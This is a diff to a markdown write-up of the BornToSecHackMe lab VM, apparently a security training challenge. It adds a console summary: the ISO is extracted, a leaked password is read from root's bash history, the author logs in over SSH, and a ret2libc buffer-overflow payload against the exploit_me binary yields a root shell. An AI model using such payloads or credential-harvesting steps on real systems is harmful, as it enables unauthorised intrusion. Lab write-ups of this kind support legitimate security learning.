@@ -1,4 +1,36 @@
-## Extracting the ISO files
+# Abstract
+
+```console
+kali@kali:~$ 7z x BornToSecHackMe-v1.1.iso
+[...]
+kali@kali:~$ cd casper
+kali@kali:casper$ ls
+README.diskdefines   filesystem.manifest-desktop  filesystem.squashfs  vmlinuz
+filesystem.manifest  filesystem.size
+kali@kali:casper$ unsquashfs filesystem.squashfs
+[...]
+kali@kali:casper$ cd squashfs-root
+kali@kali:squashfs-root$ ls
+bin   dev  home        lib    mnt  proc  run   selinux  sys  usr  vmlinuz
+boot  etc  initrd.img  media  opt  root  sbin  srv      tmp  var
+kali@kali:squashfs-root$ cd root/
+kali@kali:root$ ls -la .bash_history
+kali@kali:root$ cat .bash_history
+[...]
+adduser zaz
+646da671ca01bb5d84dbb5fb2238dc8e
+[...]
+kali@kali:root$ ssh zaz@192.168.178.62
+[...]
+zaz@BornToSecHackMe:~$ ./exploit_me `python -c 'print("A"*140 + "\x60\xb0\xe6\xb7" + "\xe0\xeb\xe5\xb7" + "\x58\xcc\xf8\xb7")'`
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA`�����X��
+# whoami
+root
+````
+
+***
+
+# Extracting the ISO files
 
 Once we have downloaded the ISO, we can extract the fileystem with 7zip. [[001]](https://www.tecmint.com/extract-files-from-iso-files-linux/)
 
@@ -29,7 +61,7 @@ Compressed: 427819008
 
 This leaves us with the files of the ISO.
 
-## Uncompressing the filesystem
+# Uncompressing the filesystem
 
 With the extracted ISO files, we can now see the compressed filesystem.
 
@@ -68,7 +100,7 @@ created 2 fifos
 
 Now we have a directory called `squashfs-root`, which contains the filesystem of the ISO.
 
-## Finding the vulnerability
+# Finding the vulnerability
 
 As we look around the filesystem we find a directory called `root` in `/`, which contains the `.bash_history` of _root_. 
 
